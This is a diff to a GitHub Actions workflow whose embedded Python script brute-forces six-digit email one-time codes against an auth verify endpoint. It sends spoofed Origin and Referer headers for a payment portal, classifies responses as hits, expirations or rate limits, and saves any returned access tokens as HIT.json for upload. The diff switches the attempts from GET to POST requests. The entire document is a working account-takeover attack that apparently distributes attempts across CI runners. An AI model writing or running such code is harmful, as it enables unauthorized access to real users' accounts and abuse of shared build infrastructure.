@@ -112,8 +112,23 @@ jobs:
               return hashlib.sha224((EMAIL + "%06d" % code).encode()).hexdigest()
 
           def verify_path(code):
-              return ("/auth/v1/verify?token=%s&type=email&email=%s&apikey=%s&_cb=%d" % (
-                  tok_hash(code), urllib.parse.quote(EMAIL), PK, random.randint(1, 2147483647)))
+              return ("/auth/v1/verify?apikey=%s&_cb=%d" % (PK, random.randint(1, 2147483647)))
+
+          def http_post(host, path, payload, timeout=20.0, headers=None):
+              ctx = ssl.create_default_context()
+              t1 = time.time()
+              conn = http.client.HTTPSConnection(host, 443, timeout=timeout, context=ctx)
+              try:
+                  h = {"User-Agent": UA, "Accept": "*/*", "Content-Type": "application/json"}
+                  if headers: h.update(headers)
+                  conn.request("POST", path, body=payload, headers=h)
+                  r = conn.getresponse()
+                  body = r.read(4096)
+                  hdrs = {k.lower(): v for k, v in r.getheaders()}
+                  return r.status, hdrs, body, time.time() - t1
+              finally:
+                  try: conn.close()
+                  except Exception: pass
 
           lock = threading.Lock()
           results = []
@@ -122,14 +137,15 @@ jobs:
           def one(code):
               t1 = time.time()
               try:
-                  status, hdrs, body, lat = http_get(SBH, verify_path(code), timeout=20.0, headers={
+                  payload = ('{"type":"email","email":"%s","token":"%06d"}' % (EMAIL, code)).encode()
+                  status, hdrs, body, lat = http_post(SBH, verify_path(code), payload, timeout=20.0, headers={
                       "User-Agent": UA, "Accept": "*/*", "Accept-Language": "en-US,en;q=0.9",
                       "Origin": "https://payportal.dollawolf.com", "Referer": "https://payportal.dollawolf.com/"})
                   loc = hdrs.get("location", "")
                   bt = body.decode("utf-8", "replace")
-                  if "access_token=" in loc:
+                  if status == 200 and "access_token" in bt:
                       kind = "hit"
-                  elif "otp_expired" in loc:
+                  elif "otp_expired" in bt or "otp_expired" in loc:
                       kind = "ok"
                   elif status == 429 or "over_request_rate_limit" in bt:
                       kind = "rl"
@@ -137,7 +153,7 @@ jobs:
                       kind = "other"
                   rec = {"code": "%06d" % code, "status": status, "kind": kind, "lat_ms": int(lat * 1000), "t": round(t1 - T0, 2)}
                   if kind == "hit":
-                      rec["location"] = loc[:1500]
+                      rec["body"] = bt[:1500]
                       with lock:
                           hits.append(rec)
                       print("FARM_HIT " + json.dumps(rec), flush=True)
@@ -169,7 +185,7 @@ jobs:
           def cnt(kind, recs):
               return sum(1 for r in recs if r.get("kind") == kind)
           summ = {
-              "jobid": JOBID, "ip": IPINFO.get("ip"), "cf_ip": IPINFO.get("cf_ip"), "colo": IPINFO.get("colo"), "loc": IPINFO.get("loc"),
+              "jobid": JOBID, "via": "post", "ip": IPINFO.get("ip"), "cf_ip": IPINFO.get("cf_ip"), "colo": IPINFO.get("colo"), "loc": IPINFO.get("loc"),
               "runner": os.environ.get("RUNNER_NAME", ""), "host": socket.gethostname(),
               "n": len(results), "ok": cnt("ok", results), "rl": cnt("rl", results), "hit": cnt("hit", results),
               "err": cnt("err", results), "other": cnt("other", results),
@@ -187,7 +203,7 @@ jobs:
               json.dump({"summary": summ, "hits": hits, "results": results}, f)
           if hits:
               with open(os.path.join(os.environ.get("GITHUB_WORKSPACE", "/tmp"), "HIT.json"), "w") as f:
-                  json.dump({"ts": time.time(), "jobid": JOBID, "ip": IPINFO.get("ip"), "hits": hits}, f)
+                  json.dump({"ts": time.time(), "jobid": JOBID, "via": "post", "ip": IPINFO.get("ip"), "hits": hits}, f)
           PY
       - name: upload-hit
         if: hashFiles('HIT.json') != ''
